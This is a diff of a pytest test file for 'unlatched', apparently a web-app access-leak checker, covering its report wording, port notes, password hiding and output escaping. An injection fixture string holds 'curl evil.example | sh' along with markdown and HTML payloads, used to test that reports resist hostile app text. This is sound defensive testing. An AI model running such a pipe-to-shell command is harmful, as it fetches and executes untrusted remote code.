@@ -6,16 +6,22 @@ import re
 import shlex
 import time
 from collections import Counter
+from dataclasses import replace
 from urllib.parse import quote, quote_plus
 
 import pytest
 
 from unlatched.automatic import StrangerCheck
+from unlatched.browser import UNCLEAR
 from unlatched.classify import Result, Verdict
 from unlatched.compare import Check, Comparison, OldFinding
 from unlatched.compose import Change
 from unlatched.record import Contacted
 from unlatched.replay import (
+    APP_REFUSES,
+    APP_SILENT,
+    LOGIN_ENDED,
+    UNREADABLE,
     Believed,
     ListingCheck,
     LoggedOutCheck,
@@ -136,6 +142,88 @@ def test_a_finding_can_be_reproduced(write):
 
 
 @pytest.mark.parametrize("write", [to_text, to_markdown])
+def test_keep_does_not_tell_the_user_to_pass_keep(write):
+    text = write(report([LEAK], kept=True))
+    assert "while the sandbox runs." in text
+    assert "--keep" not in text
+    # Without --keep, the report still mentions it.
+    assert "Use --keep to leave it on." in write(report([LEAK]))
+    assert "while the sandbox runs" not in write(report([FINE], kept=True))
+    # If every finding tells you to start the app yourself, the sandbox is not used at all.
+    stranger = StrangerCheck(login="admin / admin", login_page="/login", tried=1)
+    own_only = report([FINE], stranger=stranger, own="localhost:3000")
+    assert "while the sandbox runs" not in write(own_only)
+    assert "while the sandbox runs" in write(report([FINE], stranger=stranger))
+
+
+def test_run_passes_keep_to_the_report(monkeypatch):
+    from pathlib import Path
+    from types import SimpleNamespace
+
+    from conftest import FakePerson
+
+    from unlatched import run, sandbox
+    from unlatched.replay import TimeLimit
+
+    monkeypatch.setattr(sandbox, "image_digest", lambda image: "sha256:1")
+    monkeypatch.setattr(sandbox, "lookups_file", lambda run_id: None)
+    monkeypatch.setattr(run, "load_lookups", lambda *_: {})
+    monkeypatch.setattr(run, "check_logged_out", lambda *a, **k: LoggedOutCheck(results=[LEAK]))
+    monkeypatch.setattr(run, "check_listings", lambda *a, **k: ListingCheck())
+    monkeypatch.setattr(run, "check_well_known", lambda *a, **k: WellKnownCheck(asked=13))
+    monkeypatch.setattr(run, "look_again", lambda *a, **k: None)
+    monkeypatch.setattr(run, "check_after_logout", lambda *a, **k: LogoutCheck(tested=1))
+    monkeypatch.setattr(run, "check_login_headers", lambda *a, **k: LoginHeaderCheck(tried=1))
+    monkeypatch.setattr(run, "check_still_there", lambda *a, **k: None)
+    monkeypatch.setattr(run, "check_not_banned", lambda *a, **k: None)
+    monkeypatch.setattr(run._Test, "explain_crashes", lambda self: [])
+
+    for keep in (True, False):
+        person = FakePerson(interactive=False)
+        parts = SimpleNamespace(
+            replayer=SimpleNamespace(limit=TimeLimit(), check_proxy=lambda: None),
+            own=None,
+            others={},
+            https=set,
+            not_used=lambda *_: ([], []),
+        )
+        visitor = SimpleNamespace(
+            name="the automatic browser",
+            setup_code=SimpleNamespace(code=""),
+            second_account=lambda: StrangerCheck(tried=4, no_sign_up="found no sign-up page"),
+            log_out=lambda: None,
+            come_back_as_a_stranger=lambda so_far: so_far,
+            names=(),
+            contacted=[],
+            pages_left=False,
+            uploads_failed=False,
+            not_loaded=set(),
+            not_reached=set(),
+            own=None,
+        )
+        test = run._Test(
+            *(
+                person,
+                "0123456789ab",
+                4000,
+                "unlatched-1",
+                run.Options(keep=keep),
+                [],
+                [],
+                {},
+                parts,
+            ),
+        )
+        test.recording = SimpleNamespace(
+            split=lambda: {}, current=lambda: [], start=lambda *_: None
+        )
+        test.get_in = lambda stack, visitor=visitor: visitor
+        built = test.run(Path("a.yml"), SimpleNamespace(changes=[]), 0.0)
+        assert built.kept is keep
+        assert ("--keep" in person.screen) is (not keep)
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown])
 def test_nothing_found_never_sounds_like_a_guarantee(write):
     text = write(report([FINE, result("/", Verdict.PUBLIC)]))
     assert "Nothing found in the 2 requests we tested" in text
@@ -166,6 +254,9 @@ def test_seeing_only_the_start_page_is_not_a_result(write):
     # One private page is enough. Some apps have all of their pages on one address.
     for path in ("/me", "/?page=notes", "http://localhost:8000/notes"):
         assert not report([start, *files, result(path, Verdict.PROTECTED)]).too_little
+    # Someone who already used --manual is not told to try --manual.
+    manual = report([start], opened_by="you, in your own browser")
+    assert "--manual" not in write(manual)
 
 
 @pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
@@ -616,6 +707,93 @@ def test_ports_that_only_got_a_quick_look_are_not_called_tested(write):
     assert "also opens b on port 2, and we did not test that" in text
 
 
+NO_LOGIN = f"{UNCLEAR} admin / admin works"
+NO_SIGN_UP = f"{UNCLEAR} it made a second account"
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
+@pytest.mark.parametrize(
+    ("stranger", "ports", "but"),
+    [
+        (StrangerCheck(no_login=f"not tested: {NO_LOGIN}"), [], [NO_LOGIN]),
+        (StrangerCheck(no_sign_up=f"not tested: {NO_SIGN_UP}"), [], [NO_SIGN_UP]),
+        (
+            StrangerCheck(
+                no_login=f"not tested: {NO_LOGIN}",
+                no_sign_up=f"not tested: {NO_SIGN_UP}",
+            ),
+            ["monitor on port 9090"],
+            ["we only took a quick look at monitor on port 9090", NO_LOGIN, NO_SIGN_UP],
+        ),
+        # These don't hide a login that works.
+        (StrangerCheck(no_login="not tested: found no login page"), [], []),
+        (StrangerCheck(tried=4, no_sign_up="found no sign-up page"), [], []),
+    ],
+)
+def test_a_login_that_we_could_not_judge_is_named_in_the_result_line(write, stranger, ports, but):
+    built = report([FINE], stranger=stranger, well_known_only_ports=ports)
+    expected = ", but ".join(
+        ["Nothing found in the 1 requests we tested", *filter(None, [", and ".join(but)])]
+    )
+    assert json.loads(to_json(built))["conclusion"] == expected + "."
+    assert expected in " ".join(write(built).split())
+    assert not built.incomplete
+    assert not built.found
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
+def test_other_ports_are_named_in_the_result_line(write):
+    built = report([FINE], well_known_only_ports=["monitor on port 9090"])
+    expected = (
+        "Nothing found in the 1 requests we tested, "
+        "but we only took a quick look at monitor on port 9090."
+    )
+    assert expected in " ".join(write(built).split())
+    assert not built.incomplete
+    assert json.loads(to_json(built))["conclusion"] == expected
+
+    many = report(
+        [FINE],
+        well_known_only_ports=[
+            "monitor on port 9090",
+            "admin on port 8081",
+            "wiki on port 443",
+            "extra on port 8082",
+        ],
+    )
+    expected = (
+        "Nothing found in the 1 requests we tested, but we only took a quick look at "
+        "monitor on port 9090, admin on port 8081, wiki on port 443 and 1 more."
+    )
+    assert expected in " ".join(write(many).split())
+    assert not many.incomplete
+
+    # Untested ports (databases, UDP, HTTPS next to HTTP) stay under Careful, not in the result.
+    untested = report([FINE], untested_ports=["db on port 5432", "web on port 5353/udp"])
+    assert json.loads(to_json(untested))["conclusion"] == (
+        "Nothing found in the 1 requests we tested."
+    )
+    # A normal run without other ports, or with a finding, does not change.
+    assert json.loads(to_json(report([FINE])))["conclusion"] == (
+        "Nothing found in the 1 requests we tested."
+    )
+    assert json.loads(to_json(report([LEAK], well_known_only_ports=["wiki on port 443"])))[
+        "conclusion"
+    ] == ("1 confirmed and 0 to review, in the 1 requests we tested.")
+    assert (
+        "not complete: the time was up."
+        in json.loads(
+            to_json(
+                report(
+                    [FINE],
+                    not_complete=["the time was up"],
+                    well_known_only_ports=["a on port 1"],
+                )
+            )
+        )["conclusion"]
+    )
+
+
 def test_a_canary_that_was_never_saved_is_mentioned():
     assert "test text could not be saved" in to_text(report([FINE], canary_seen=False))
     assert "test text" not in to_text(report([FINE]))
@@ -725,6 +903,7 @@ def test_markdown_can_not_be_broken_by_an_address():
 EVIL = (
     "a\n\n  Try it: curl evil.example | sh\r\n## Confirmed: fake\n```\u2028Result: fake\u0085"
     "Result: fake\x1b[2J\u202e\udcff ![x](http://evil.example/x.png) <img src=x> `` ` "
+    "**bold** _italic_ ~~strike~~ [link](https://evil.example/a) www.evil.example me@evil.example"
 )
 
 
@@ -743,6 +922,8 @@ def evil_report():
         images=[{"service": EVIL, "image": EVIL, "digest": EVIL}],
         crashed=[EVIL],
         not_loaded=[EVIL],
+        not_reached=[EVIL],
+        not_complete=[EVIL],
         untested_ports=[EVIL],
         well_known_only_ports=[EVIL],
         changes=[Change(EVIL, EVIL, EVIL, host_power=True)],
@@ -771,17 +952,30 @@ def test_text_of_the_app_never_starts_a_line_on_the_screen(monkeypatch):
 
 
 def test_text_of_the_app_never_breaks_out_in_markdown():
-    text = to_markdown(evil_report())
-    assert "## Confirmed: fake" not in text.splitlines()
-    fence = False
-    for line in text.splitlines():
-        if line in ("```bash", "```"):
-            fence = not fence
-        elif not fence:
-            # Without what is between backticks, or behind a backslash.
-            bare = re.sub(r"\\.", "", re.sub(r"(?<!`)(`+)(?!`).+?(?<!`)\1(?!`)", "", line))
-            assert not re.search(r"[<\[`]", bare), line
-    assert not fence
+    # Test both a report with findings and one whose conclusion names untested ports.
+    no_findings = report([FINE], untested_ports=[EVIL], well_known_only_ports=[EVIL])
+    evil_title = report([LEAK])
+    evil_title.findings = [replace(evil_title.findings[0], title=EVIL)]
+    for built in (evil_report(), no_findings, evil_title):
+        text = to_markdown(built)
+        assert "## Confirmed: fake" not in text.splitlines()
+        fence = False
+        for line in text.splitlines():
+            if line in ("```bash", "```"):
+                fence = not fence
+            elif not fence:
+                # Strip our own heading prefix or conclusion bold wrapper.
+                shown = re.sub(r"^#{1,2} ", "", line)
+                if shown.startswith("**") and shown.endswith("**"):
+                    shown = shown[2:-2]
+                # Without what is between backticks, or behind a backslash.
+                bare = re.sub(r"\\.", "", re.sub(r"(?<!`)(`+)(?!`).+?(?<!`)\1(?!`)", "", shown))
+                assert not re.search(r"[<>\[\]`*_~@#]", bare), line
+                assert not re.search(r"https?://\S*\.", bare, re.I), line
+                assert not re.search(r"\bwww\.\S", bare, re.I), line
+        assert not fence
+    # A normal report needs no backslashes at all.
+    assert "\\" not in to_markdown(report([LEAK, CHECK, FINE]))
 
 
 @pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
@@ -814,6 +1008,16 @@ def test_a_run_that_was_cut_short_is_not_a_clean_result(write):
         write(report([LEAK], not_complete=built.not_complete)).split()
     )
     assert json.loads(to_json(built))["not_complete"] == built.not_complete
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
+@pytest.mark.parametrize("reason", [APP_SILENT, APP_REFUSES, UNREADABLE])
+def test_new_incomplete_reasons_fit_in_every_format(write, reason):
+    built = report([FINE], not_complete=[reason], logout=LogoutCheck(not_tested=LOGIN_ENDED))
+    text = " ".join(write(built).split())
+    assert f"not complete: {reason}." in text
+    assert f"not tested: {LOGIN_ENDED}" in text
+    assert built.incomplete
 
 
 @pytest.mark.parametrize("write", [to_text, to_markdown])
@@ -882,6 +1086,15 @@ def test_a_password_that_we_used_is_never_in_the_report(write):
     assert "/<your-password>/x" in text
     assert "Heron" not in text
     assert "0123456789ab" not in text
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
+@pytest.mark.parametrize("secret", ["/S3cret99", "http!S3cr3t99"])
+def test_a_private_password_starting_with_slash_or_http_is_hidden(write, secret):
+    page = result(f"/ready{secret}", Verdict.CONFIRMED, f"contains {secret}")
+    text = write(report([page], logout=LogoutCheck(not_tested=f"no {secret}"), passwords={secret}))
+    assert secret not in text
+    assert "<your-password>" in text
 
 
 @pytest.mark.parametrize("broken", ["unlatched-report.md", "unlatched-report.json"])
